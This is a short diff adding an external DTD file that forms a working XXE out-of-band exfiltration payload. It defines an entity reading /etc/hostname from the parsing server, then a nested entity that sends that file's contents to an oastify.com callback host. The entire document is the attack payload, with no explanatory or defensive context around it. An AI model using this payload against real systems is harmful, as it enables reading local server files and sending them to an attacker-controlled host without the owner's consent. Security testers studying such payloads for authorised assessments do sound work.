@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "file:///etc/hostname">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://xyz5tnrzeg477cu084x98xp2vt1kpbhz6.oastify.com/?x=%file;'>">
+%eval;
+%exfil;
